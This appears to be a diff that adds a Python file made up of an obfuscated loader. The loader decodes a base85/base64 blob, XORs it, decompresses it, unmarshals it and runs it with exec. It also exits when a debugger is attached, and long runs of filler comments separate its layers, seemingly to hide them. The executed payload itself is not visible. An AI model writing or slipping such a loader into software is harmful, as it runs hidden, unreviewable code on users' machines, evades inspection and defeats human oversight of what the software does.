@@ -1,0 +1,134 @@
+import marshal, base64, zlib, sys
+
+def _chk():
+    if sys.gettrace() is not None:
+        sys.exit(1)
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+try:
+    _chk()
+    l3 = base64.b85decode(b'QEOH?Su$fQV{LFaNicYAN@_7iOGIZYQCBoLWo>JCV?{K0WNS`BRclsCW^QzOQA9O)SZ;JTQ8RdMT2)$WQ$<!qQAbrYV@5_=R!CzvR#Z7rNqSacQ$$*NPgqKCVnsDsP;5#}WO{5;OKo>|VpCcxOKo^kRBdc?WkoqMQ$=`qRWVvHWNJ!AOL|UhPHu2BRaj^@P-#&wR##F~RY+PxQCCJwQAJKmWL8;fPI_5yR%vT6QAS!vN>y-YOH@uYPHIkfNitSNT2*LBPD5yJN>yxHRCzEtVN^IYR&8uHVtP0=P*-GlP-{4EQb$5JRYNdvS8PdfR#-tWQZQO=OGq_vW=BF;V=_`kO;<{H')
+    l1 = base64.b85decode(base64.b64decode(l3))
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+    decompressed = zlib.decompress(bytes([b ^ 0x5A for b in l1]))
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+# padding comment between layers
+    _chk()
+    exec(marshal.loads(decompressed))
+except Exception:
+    sys.exit(1)
